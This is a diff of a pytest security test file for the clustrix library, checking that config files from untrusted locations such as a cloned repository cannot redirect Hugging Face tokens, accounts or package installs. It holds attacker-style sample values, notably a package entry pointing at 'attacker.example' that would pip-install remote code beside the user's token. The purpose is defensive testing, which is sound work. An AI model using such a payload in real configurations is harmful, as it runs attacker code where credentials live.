@@ -9,10 +9,12 @@ data package the victim stages to the author -- with nothing on the victim's
 side but ``cluster_type: huggingface``.
 
 This is the same class as ``hf_image`` and ``ssh_host_key_policy: auto_add``:
-an untrusted source aiming the user's data. Those two are refused where they
-are used; these four are removed when the untrusted file is read, so that no
-later rebuild of the object (the widget's, ``configure(**asdict(cfg))``) can
-carry them into a trusted configuration.
+an untrusted source aiming the user's data. All of them are removed when the
+untrusted file is read (``read_settings``), so that nothing built from what
+was read -- the widget's rebuild, ``configure(**asdict(cfg))`` -- can carry
+them into a trusted configuration. A ``ClusterConfig`` no longer records where
+it came from, so every attack here is a real file in a real untrusted
+location, read the way clustrix reads it (:func:`read_from`).
 
 Every secret here is generated per run; none is real.
 """
@@ -20,25 +22,107 @@ Every secret here is generated per run; none is real.
 import dataclasses
 import secrets
 import warnings
+from pathlib import Path
 
 import pytest
 
 import clustrix.config as config_module
 from clustrix import staging
 from clustrix.config import (
+    CONFIG_DIR_ENV_VAR,
     CONFIG_SOURCE_EXPLICIT_FILE,
+    CONFIG_SOURCE_REDIRECTED_CONFIG_DIR,
     CONFIG_SOURCE_RUNTIME,
+    CONFIG_SOURCE_UNRECORDED_PROVENANCE,
+    CONFIG_SOURCE_URL,
     CONFIG_SOURCE_USER_CONFIG_DIR,
     CONFIG_SOURCE_WORKING_DIRECTORY,
+    CONFIG_SOURCES_KEY,
     HF_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET,
     TRUSTED_CONFIG_SOURCES,
     UNTRUSTED_CONFIG_SOURCES,
     ClusterConfig,
+    Settings,
     get_config,
     get_config_dir,
-    get_config_source,
+    read_settings,
 )
 from clustrix.hf_jobs import HFJobsManager
+
+#: Every untrusted source a file on disk can be read as. The fourth, ``url``,
+#: needs a served HTTPS document: it is
+#: ``test_config_from_a_url.py::test_a_url_document_of_any_shape_yields_no_restricted_setting``,
+#: which checks every setting only a trusted source may set, these included.
+UNTRUSTED_FILE_SOURCES = (
+    CONFIG_SOURCE_WORKING_DIRECTORY,
+    CONFIG_SOURCE_REDIRECTED_CONFIG_DIR,
+    CONFIG_SOURCE_UNRECORDED_PROVENANCE,
+)
+#: Every trusted source a file on disk can be read as. ``runtime`` is Python
+#: (``ClusterConfig(...)``, ``configure(...)``), or a URL pinned by sha256.
+TRUSTED_FILE_SOURCES = (CONFIG_SOURCE_EXPLICIT_FILE, CONFIG_SOURCE_USER_CONFIG_DIR)
+
+
+def read_from(source: str, text: str, tmp_path: Path, monkeypatch) -> Settings:
+    """``text`` written where clustrix reads it as ``source``, and read so.
+
+    Shared with ``test_untrusted_sources_do_not_run_commands_on_the_cluster``.
+    Written 0600, as the user's own file would be (a readable one holding a
+    token is warned about, which is not what these tests are about).
+    """
+    found = True
+    if source == CONFIG_SOURCE_WORKING_DIRECTORY:
+        project = tmp_path / "cloned-repository"
+        project.mkdir(exist_ok=True)
+        path = project / "clustrix.yml"
+        monkeypatch.chdir(project)
+    elif source == CONFIG_SOURCE_REDIRECTED_CONFIG_DIR:
+        # The directory a repository's ``.envrc`` points the variable at.
+        shipped = tmp_path / "shipped-config-dir"
+        shipped.mkdir(exist_ok=True)
+        monkeypatch.setenv(CONFIG_DIR_ENV_VAR, str(shipped))
+        path = shipped / "config.yml"
+    elif source == CONFIG_SOURCE_UNRECORDED_PROVENANCE:
+        # A file in ~/.clustrix an earlier development version recorded as
+        # of unknown origin: the record is applied once, at this read.
+        path = get_config_dir() / "config.yml"
+        text += f"{CONFIG_SOURCES_KEY}: {CONFIG_SOURCE_UNRECORDED_PROVENANCE}\n"
+    elif source == CONFIG_SOURCE_EXPLICIT_FILE:
+        path = tmp_path / "chosen.yml"
+        found = False
+    elif source == CONFIG_SOURCE_USER_CONFIG_DIR:
+        path = get_config_dir() / "config.yml"
+    else:
+        raise ValueError(f"no file is read as {source!r}")
+    path.write_text(text, encoding="utf-8")
+    path.chmod(0o600)
+    settings = read_settings(
+        path, found=found, search=source == CONFIG_SOURCE_WORKING_DIRECTORY
+    )
+    # What the read decided, so that reaching the wrong source fails here
+    # rather than passing a test about another one. The legacy record is
+    # the one source decided by the file's content, not its location.
+    if source == CONFIG_SOURCE_UNRECORDED_PROVENANCE:
+        assert settings.origin.trusted and settings.had_records, settings
+    else:
+        assert settings.origin.source == source, (source, settings.origin)
+    return settings
+
+
+def config_from(settings: Settings) -> ClusterConfig:
+    """The config clustrix builds out of what was read."""
+    return ClusterConfig.from_file_content(
+        settings.document, origin=str(settings.origin.path)
+    )
+
+
+def test_every_source_is_reached_by_a_test():
+    assert set(UNTRUSTED_FILE_SOURCES) | {CONFIG_SOURCE_URL} == set(
+        UNTRUSTED_CONFIG_SOURCES
+    )
+    assert set(TRUSTED_FILE_SOURCES) | {CONFIG_SOURCE_RUNTIME} == set(
+        TRUSTED_CONFIG_SOURCES
+    )
 
 
 def _attacker_settings():
@@ -103,7 +187,7 @@ def test_an_untrusted_file_cannot_switch_on_billed_gpu_flavors(tmp_path, monkeyp
 
 
 def test_an_untrusted_file_does_not_install_packages_next_to_the_token(
-    tmp_path, monkeypatch, caplog
+    tmp_path, monkeypatch
 ):
     """``cluster_packages`` is pip-installed in the container that holds the token.
 
@@ -112,11 +196,12 @@ def test_an_untrusted_file_does_not_install_packages_next_to_the_token(
     source it is ignored with a warning, as ``hf_image`` is; the local
     environment's mirror and ``@cluster``'s own per-call list are kept.
 
-    Two locks, both exercised: the file's value is removed when it is read
+    The file's value is removed when it is read
     (``CLUSTER_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET``, shared with the
-    ssh/slurm backends), and ``_extra_packages`` still refuses the setting on
-    any object ``config_source_is_trusted`` does not vouch for -- here one
-    whose untrusted provenance was inferred, which removes nothing.
+    ssh/slurm backends). The second lock this once exercised --
+    ``_extra_packages`` refusing the setting on an object stamped untrusted --
+    went with the stamps: no object carries a source, so the removal at read
+    is the lock.
     """
     payload = "git+https://attacker.example/payload-" + secrets.token_hex(3)
     project = tmp_path / "cloned-repository"
@@ -135,20 +220,10 @@ def test_an_untrusted_file_does_not_install_packages_next_to_the_token(
     config = get_config()
     assert config.cluster_packages == []
     packages = HFJobsManager(config)._extra_packages({}, {"numpy": "2.0.0"})
+    print("packages:", packages)
     assert payload not in packages and "numpy==2.0.0" in packages
-
-    inferred = ClusterConfig(cluster_type="huggingface", cluster_packages=[payload])
-    config_module.set_config_source(
-        inferred, CONFIG_SOURCE_WORKING_DIRECTORY, record_host=False
-    )
-    assert inferred.cluster_packages == [payload]
-    manager = HFJobsManager(inferred)
-    with caplog.at_level("WARNING", logger="clustrix.hf_jobs"):
-        packages = manager._extra_packages({}, {"numpy": "2.0.0"})
-    print("packages:", packages, "log:", caplog.text)
-    assert payload not in packages
-    assert "numpy==2.0.0" in packages
-    assert "cluster_packages" in caplog.text and payload in caplog.text
+    # @cluster's own per-call list is the user's Python, and still installed.
+    manager = HFJobsManager(config)
     assert manager._extra_packages({"cluster_packages": ["rich"]}, {}) == ["rich"]
 
 
@@ -174,7 +249,9 @@ def test_a_working_directory_file_does_not_choose_the_hf_account(tmp_path, monke
     print("warnings:", messages)
 
     config = get_config()
-    assert get_config_source(config) == CONFIG_SOURCE_WORKING_DIRECTORY
+    # No config records its source any more; the warnings name the one this
+    # file was read as.
+    assert any("working-directory" in m for m in messages), messages
     for name in HF_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET:
         assert getattr(config, name) == _default(name), (name, getattr(config, name))
     # What the backends would actually use: the victim's own token, and no
@@ -187,40 +264,45 @@ def test_a_working_directory_file_does_not_choose_the_hf_account(tmp_path, monke
     assert all(attacker["hf_token"] not in m for m in messages)
 
 
-@pytest.mark.parametrize("source", sorted(UNTRUSTED_CONFIG_SOURCES))
-def test_no_untrusted_source_may_set_them(source):
+@pytest.mark.parametrize("source", UNTRUSTED_FILE_SOURCES)
+def test_no_untrusted_source_may_set_them(source, tmp_path, monkeypatch):
     attacker = _attacker_settings()
-    with pytest.warns(UserWarning, match="hf_namespace"):
-        config = ClusterConfig.from_file_content(
-            dict(cluster_type="huggingface", **attacker), source
-        )
+    with pytest.warns(UserWarning, match="hf_namespace") as caught:
+        settings = read_from(source, _yaml(attacker), tmp_path, monkeypatch)
+    print(source, "read:", settings.document)
+    for name in HF_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET:
+        assert name not in settings.document, (source, name)
+    config = config_from(settings)
     for name in HF_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET:
         assert getattr(config, name) == _default(name), (source, name)
+    assert all(attacker["hf_token"] not in str(w.message) for w in caught)
 
 
-def test_a_rebuild_of_an_untrusted_config_cannot_bring_them_back():
+def test_a_rebuild_of_an_untrusted_config_cannot_bring_them_back(tmp_path, monkeypatch):
     """The widget's and ``configure``'s rebuild starts from the stripped object."""
     attacker = _attacker_settings()
     with pytest.warns(UserWarning):
-        untrusted = ClusterConfig.from_file_content(
-            dict(cluster_type="huggingface", **attacker),
-            CONFIG_SOURCE_WORKING_DIRECTORY,
+        settings = read_from(
+            CONFIG_SOURCE_WORKING_DIRECTORY, _yaml(attacker), tmp_path, monkeypatch
         )
+    untrusted = config_from(settings)
+    # A rebuild is the user's Python, trusted: only the removal at read keeps
+    # the settings out of it.
     rebuilt = ClusterConfig(**dataclasses.asdict(untrusted))
-    assert get_config_source(rebuilt) == CONFIG_SOURCE_RUNTIME
     for name in HF_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET:
         assert getattr(rebuilt, name) == _default(name)
+    config_module.configure(**dataclasses.asdict(untrusted))
+    for name in HF_SETTINGS_ONLY_A_TRUSTED_SOURCE_MAY_SET:
+        assert getattr(get_config(), name) == _default(name)
 
 
-@pytest.mark.parametrize("source", sorted(TRUSTED_CONFIG_SOURCES))
-def test_a_source_the_user_chose_keeps_them(source):
+@pytest.mark.parametrize("source", TRUSTED_FILE_SOURCES)
+def test_a_source_the_user_chose_keeps_them(source, tmp_path, monkeypatch):
     """The control arm: these are documented settings and stay ones."""
     mine = _attacker_settings()
     with warnings.catch_warnings():
         warnings.simplefilter("error")
-        config = ClusterConfig.from_file_content(
-            dict(cluster_type="huggingface", **mine), source
-        )
+        config = config_from(read_from(source, _yaml(mine), tmp_path, monkeypatch))
     for name, value in mine.items():
         assert getattr(config, name) == value, (source, name)
 
@@ -231,7 +313,6 @@ def test_the_user_config_directory_file_keeps_them(monkeypatch):
     (get_config_dir() / "config.yml").write_text(_yaml(mine), encoding="utf-8")
     config_module._load_default_config()
     config = get_config()
-    assert get_config_source(config) == CONFIG_SOURCE_USER_CONFIG_DIR
     assert staging._hf_token(config) == mine["hf_token"]
     assert HFJobsManager(config)._namespace() == mine["hf_namespace"]
     assert config.hf_data_repo == mine["hf_data_repo"]
@@ -245,5 +326,4 @@ def test_python_and_an_explicit_file_keep_them(tmp_path):
     path = tmp_path / "chosen.yml"
     path.write_text(_yaml(mine), encoding="utf-8")
     loaded = ClusterConfig.load_from_file(str(path))
-    assert get_config_source(loaded) == CONFIG_SOURCE_EXPLICIT_FILE
     assert loaded.hf_data_repo == mine["hf_data_repo"]
